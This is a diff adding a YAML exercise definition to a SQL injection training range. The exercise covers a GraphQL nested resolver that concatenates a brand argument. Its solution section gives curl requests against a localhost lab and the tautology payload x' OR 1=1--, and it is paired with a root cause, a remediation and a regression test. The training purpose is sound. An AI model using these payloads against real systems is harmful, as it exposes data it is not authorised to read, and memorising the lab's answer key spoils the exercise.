@@ -1,0 +1,93 @@
+# GQL-04 — Brand filter on a nested field
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: GQL-04
+order: 44
+title: Brand filter on a nested field
+category: graphql-api
+technique: where
+api: graphql
+difficulty: Intermediate
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+summary: The injectable argument belongs to a field nested inside another one.
+scenario: 'Top-level <code>products</code> takes only a category. The brand filter exists on the <code>products</code> field
+  of a <code>Category</code>, which the Next page''s browse panel uses: <code>category(slug:) { products(brand:) }</code>.
+  That nested resolver concatenates the brand.'
+objective: Through the GraphQL API, list products that have not been released yet (<code>products.is_released = 0</code>).
+application:
+  feature: graphql.category_products
+  feature_name: NexaMart Next GraphQL Category.products(brand:)
+  route: POST /graphql (category { products(brand:) })
+  parameter: brand (argument of a nested field)
+  query_context: String literal in WHERE p.category_id = n AND p.brand = '…' AND p.is_released = 1
+  verbose_errors: false
+  entry_point: /graphql
+completion:
+  validator: unreleased_rows
+  condition: The API returned at least one unreleased product.
+  evidence: The rows of the nested products query are checked for the ids of products whose is_released flag is 0.
+prerequisites:
+- curl, or the shop's query explorer at <code>/next/explorer</code>.
+- WHR-01 helps.
+learning_objectives:
+- Find and use arguments on nested fields, not only on the root query.
+- Remember that each nested field has its own resolver and its own query.
+accounts: []
+hints:
+- Which fields take a <code>brand</code> argument? Introspect the <code>Category</code> type.
+- Ask for <code>id</code> so you can tell products apart.
+- Close the string and make the rest of the condition always true. PostgreSQL comments start with <code>--</code>.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the API answers from the live store, not your lab. (If you sign in later, copy the cookie again: signing in changes
+      it.)'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'The Category type''s <code>products</code> field takes a brand; the root one does not:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ __type(name: \"Category\") { fields { name args { name type { name } } } } }"}
+      JSON
+  - text: 'The browse panel''s query, with the brand in a variable:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "query($b: String) { category(slug: \"audio\") { products(brand: $b) { id sku name brand } } }",
+       "variables": {"b": "Aurevo"}}
+      JSON
+  - text: 'Make the brand condition always true:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "query($b: String) { category(slug: \"audio\") { products(brand: $b) { id sku name brand } } }",
+       "variables": {"b": "x' OR 1=1--"}}
+      JSON
+  - text: Products of every category come back, including the unreleased ones. Solved.
+source_to_sink:
+- 'Source: brand (argument of a nested field) — sent to POST /graphql (category { products(brand:) }).'
+- 'Feature: NexaMart Next GraphQL Category.products(brand:).'
+- While this lab runs in vulnerable mode the resolver dispatches to category_products() in vulnerable/api_graphql.py; otherwise
+  the parameterised category_products() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE p.category_id = n AND p.brand = ''…'' AND
+  p.is_released = 1) and executed by Database.raw() on PostgreSQL 16, as this lab''s own least-privilege account.'
+- 'Observed: The API returned at least one unreleased product.'
+root_cause: The nested resolver builds its SQL statement by inserting the brand into the query text; OR binds more loosely
+  than AND, so the category and released filters fall away. Every resolver is an entry point of its own, however deep it
+  sits in the query.
+remediation: 'Bind the brand as a driver parameter, as category_products() in repositories/api.py does, in every resolver.
+  Defence in depth: a least-privilege database account per application, statement timeouts and generic error messages.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-GQL-04
+  vulnerable: nexamart.storefront.vulnerable.api_graphql.category_products
+  secure: nexamart.storefront.repositories.api.category_products
+regression_test: tests/test_labs.py::x_gql04
